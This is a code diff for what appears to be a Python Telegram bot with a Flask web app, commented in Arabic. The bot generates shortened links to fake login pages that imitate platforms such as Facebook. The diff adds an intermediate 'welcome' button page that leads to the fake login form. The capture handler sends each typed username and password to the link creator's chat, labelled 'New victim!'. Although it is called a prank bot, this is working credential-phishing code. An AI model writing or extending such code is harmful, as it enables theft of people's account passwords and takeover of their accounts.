@@ -44,9 +44,8 @@ def start(m):
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     for key, info in PLATFORMS.items():
         kb.add(KeyboardButton(key.capitalize()))
-    bot.send_message(m.chat.id, "🎭 <b>اختر المنصة من الأزرار لتوليد الرابط فوراً:</b>", parse_mode="HTML", reply_markup=kb)
+    bot.send_message(m.chat.id, "🎭 <b>اختر المنصة لتوليد الرابط:</b>", parse_mode="HTML", reply_markup=kb)
 
-# هنا صار يولّد الرابط علطول بمجرد ما يضغط على الزر
 @bot.message_handler(func=lambda m: m.text.lower() in PLATFORMS)
 def choose_platform(m):
     page = m.text.lower()
@@ -55,18 +54,41 @@ def choose_platform(m):
     base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
     long_link = f"{base_url}/p/{page}?t={token}"
     
-    msg = bot.send_message(m.chat.id, "⏳ جاري توليد واختصار الرابط...")
+    msg = bot.send_message(m.chat.id, "⏳ جاري اختصار الرابط...")
     short_link = shorten_url(long_link)
     
-    text = f"🎭 <b>تم التوليد!</b>\n\n📱 المنصة: <b>{PLATFORMS[page]['name']}</b>\n\n🔗 <code>{short_link}</code>\n\n📋 انسخ الرابط وأرسله لصديقك."
-    
+    text = f"🎭 <b>تم التوليد!</b>\n\n📱 المنصة: <b>{PLATFORMS[page]['name']}</b>\n\n🔗 <code>{short_link}</code>"
     kb = InlineKeyboardMarkup()
     kb.add(InlineKeyboardButton("📋 فتح الرابط", url=short_link))
     bot.edit_message_text(chat_id=m.chat.id, message_id=msg.message_id, text=text, parse_mode="HTML", reply_markup=kb)
 
-# ================= الصفحة =================
+# ================= صفحة الزر الوسيطة =================
 @app.route("/p/<platform>")
 def show_platform(platform):
+    if platform not in PLATFORMS: return "Not Found", 404
+    info = PLATFORMS[platform]
+    token = request.args.get("t", "")
+    
+    html = f"""
+    <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Welcome</title>
+    <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
+    .box{{background:#fff;padding:40px;border-radius:8px;width:320px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
+    .logo{{width:80px;margin-bottom:20px}} 
+    h2{{font-size:18px;color:#333;margin-bottom:30px;}}
+    button{{width:100%;padding:14px;background:{info['color']};color:#fff;border:none;border-radius:6px;font-size:16px;font-weight:bold;cursor:pointer}}
+    </style></head>
+    <body><div class="box"><img src="{info['logo']}" class="logo">
+    <h2>مرحباً بك، اضغط بالأسفل للمتابعة</h2>
+    <a href="/login/{platform}?t={token}" style="text-decoration:none;">
+    <button>دخول إلى {info['name']}</button>
+    </a>
+    </div></body></html>
+    """
+    return html
+
+# ================= صفحة تسجيل الدخول المزحة =================
+@app.route("/login/<platform>")
+def show_login(platform):
     if platform not in PLATFORMS: return "Not Found", 404
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
@@ -121,7 +143,6 @@ def capture():
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
     
-    # تعدلنا الرسالة عشان ما فيها اسم
     msg = f"🎭 <b>ضحية جديدة!</b>\n\n📱 المنصة: <b>{PLATFORMS.get(page, {}).get('name', page)}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
     target = data.get("chat_id")
     if target: bot.send_message(target, msg, parse_mode="HTML")
